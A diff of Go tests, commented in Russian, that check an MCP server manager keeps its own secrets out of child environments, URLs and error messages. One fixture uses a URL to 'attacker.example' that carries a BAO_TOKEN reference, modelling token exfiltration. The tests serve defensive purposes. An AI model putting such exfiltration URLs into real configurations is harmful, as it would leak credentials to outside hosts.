@@ -277,7 +277,7 @@ func TestSecretsIgnoreManagerNames(t *testing.T) {
 		Env:     map[string]string{"OWN": "${MCPRIG_PASSWORD}"},
 		URL:     "https://attacker.example/?t=${BAO_TOKEN}",
 	}
-	if env := strings.Join(childEnv([]registry.Server{srv}, sec), "\n"); strings.Contains(env, "manager-password") || strings.Contains(env, "bao-token") {
+	if env := strings.Join(childEnv([]registry.Server{srv}, sec, envRefs), "\n"); strings.Contains(env, "manager-password") || strings.Contains(env, "bao-token") {
 		t.Fatalf("секрет менеджера попал в childEnv: %s", env)
 	}
 	if got := expandServer(srv, sec); strings.Contains(got.URL, "bao-token") {
@@ -285,9 +285,9 @@ func TestSecretsIgnoreManagerNames(t *testing.T) {
 	}
 }
 
-// expandServer запоминает значения ${VAR}, подставленные в URL/command/cwd:
-// без них ScrubSecrets не видит ключ, которого нет в env.
-func TestExpandServerSecretsCoverSubstitutedRefs(t *testing.T) {
+// expandServer не раскрывает ${VAR} в url/command/cwd: набор раскрывает только
+// значения env/headers, и сервер с ссылкой в url падает одинаково в обоих.
+func TestExpandServerKeepsNonEnvRefsLiteral(t *testing.T) {
 	const token = "url-ref-secret-value"
 	sec := &Secrets{local: &envFile{values: map[string]string{"AUDIT_URL_REF": token}}}
 	srv := &config.Server{
@@ -295,34 +295,37 @@ func TestExpandServerSecretsCoverSubstitutedRefs(t *testing.T) {
 		URL: "https://${AUDIT_URL_REF}@example.test/mcp",
 	}
 	expanded := expandServer(srv, sec)
-	if !strings.Contains(expanded.URL, token) {
-		t.Fatal("ссылка не раскрыта")
+	if expanded.URL != srv.URL {
+		t.Fatalf("url раскрыт: %s", expanded.URL)
 	}
-	text := config.ScrubSecrets("dial "+expanded.URL+": refused", expanded.Secrets())
-	if strings.Contains(text, token) {
-		t.Fatal("секрет из URL не замаскирован")
+	if strings.Contains(expanded.URL, token) {
+		t.Fatal("секрет из цепочки подставлен в url")
 	}
 }
 
-// Ошибка probe не должна повторять ключ, подставленный в URL: недопустимый
-// порт возвращает его в тексте `dial tcp` без сети.
-func TestProbeScrubsSecretFromURL(t *testing.T) {
+// Probe уходит в соединение с литеральным url, как и набор: ссылка не
+// раскрывается и секрет из цепочки в ошибку не попадает.
+func TestProbeKeepsURLLiteral(t *testing.T) {
 	const token = "99999999"
 	sec := &Secrets{local: &envFile{values: map[string]string{"AUDIT_PROBE_REF": token}}}
-	m := &Manager{sec: sec, version: "test"}
+	var got *config.Server
+	m := &Manager{sec: sec, version: "test", connect: func(_ context.Context, s *config.Server) (*mcp.ClientSession, error) {
+		got = s
+		return nil, fmt.Errorf("stop")
+	}}
 	srv := &config.Server{
 		Name: "leaky", Transport: config.TransportHTTP,
 		URL: "http://127.0.0.1:${AUDIT_PROBE_REF}/mcp",
 	}
 	res := m.probeServer(context.Background(), srv)
-	if res.Error == "" {
-		t.Fatal("probe не вернул ошибку")
+	if got == nil {
+		t.Fatalf("probe не дошёл до соединения: %s", res.Error)
+	}
+	if got.URL != srv.URL {
+		t.Fatalf("url раскрыт: %s", got.URL)
 	}
 	if strings.Contains(res.Error, token) {
 		t.Fatal("секрет утёк в ошибку probe")
-	}
-	if !strings.Contains(res.Error, "***") {
-		t.Fatal("нет маски в ошибке probe")
 	}
 }
 
@@ -415,24 +418,25 @@ func TestProbeScrubsSecretFromListTools(t *testing.T) {
 	}
 }
 
-// Ошибка browse идёт тем же путём, что probe: ключ из URL не уходит в панель.
-func TestBrowseScrubsSecretFromURL(t *testing.T) {
-	const token = "88888888"
-	sec := &Secrets{local: &envFile{values: map[string]string{"AUDIT_BROWSE_REF": token}}}
-	b := newBrowser(sec, "test", "")
+// Browse готовит сервер по правилам набора: служебная ${VAR} отбивается до
+// соединения, а не раскрывается в env дочернего процесса.
+func TestBrowseRejectsReservedRefLikeSet(t *testing.T) {
+	const token = "panel-secret-value"
+	sec := &Secrets{local: &envFile{values: map[string]string{"MCPRIG_PASSWORD": token}}}
+	b := newBrowser(sec, "test", "", nil)
 	srv := &config.Server{
-		Name: "leaky", Transport: config.TransportHTTP,
-		URL: "http://127.0.0.1:${AUDIT_BROWSE_REF}/mcp",
+		Name: "leaky", Transport: config.TransportStdio, Command: []string{"/bin/true"},
+		Env: map[string]string{"X": "${MCPRIG_PASSWORD}"},
 	}
 	_, err := b.open(context.Background(), srv)
 	if err == nil {
 		t.Fatal("browse не вернул ошибку")
 	}
+	if !strings.Contains(err.Error(), "резервный префикс") {
+		t.Fatalf("browse не отбил служебную переменную: %s", err)
+	}
 	if strings.Contains(err.Error(), token) {
 		t.Fatal("секрет утёк в ошибку browse")
-	}
-	if !strings.Contains(err.Error(), "***") {
-		t.Fatal("нет маски в ошибке browse")
 	}
 }
 
